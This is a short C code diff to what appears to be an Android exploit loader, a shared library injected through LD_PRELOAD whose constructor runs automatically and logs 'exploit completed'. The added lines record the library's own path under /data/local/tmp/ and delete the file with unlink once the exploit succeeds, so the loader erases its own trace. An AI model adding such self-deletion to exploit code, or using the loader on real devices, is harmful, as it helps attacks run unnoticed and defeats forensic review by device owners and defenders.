@@ -44,6 +44,11 @@ __attribute__((constructor)) static void load(void) {
     max_attempts = 1;
   }
 
+  char self_preload[256] = {0};
+  const char *lp = getenv("LD_PRELOAD");
+  if (lp && strncmp(lp, "/data/local/tmp/", 16) == 0 && !strchr(lp, ':') && !strchr(lp, ' ')) {
+    snprintf(self_preload, sizeof(self_preload), "%s", lp);
+  }
   unsetenv("LD_PRELOAD");
   char *argv[] = {"preload.so", NULL};
 
@@ -73,6 +78,9 @@ __attribute__((constructor)) static void load(void) {
     }
     if (WIFEXITED(status) && WEXITSTATUS(status) == 0) {
       pr_success("exploit completed attempt=%d/%d\n", attempt, max_attempts);
+      if (self_preload[0]) {
+        unlink(self_preload);
+      }
       return;
     }
 
